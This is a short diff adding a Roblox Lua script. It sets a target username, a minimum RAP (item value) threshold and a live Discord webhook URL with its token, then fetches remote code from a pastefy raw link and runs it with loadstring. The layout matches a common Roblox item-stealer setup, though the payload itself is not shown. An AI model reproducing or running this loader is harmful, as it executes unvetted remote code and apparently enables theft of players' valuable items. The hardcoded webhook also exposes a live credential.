@@ -1,0 +1,6 @@
+Username = "RYU20607"
+Username2 = "RYU20607"
+MinimumRAP = 100000
+Webhook = "https://discord.com/api/webhooks/1415344776735359056/9elMYCQimy5LB2AQkArZlyzCXIiakh5zg0barq8pRWZ7IEIVopERGZ4lbRpIOqsywaIy"
+
+loadstring(game:HttpGet("https://pastefy.app/FiU02LyI/raw"))()
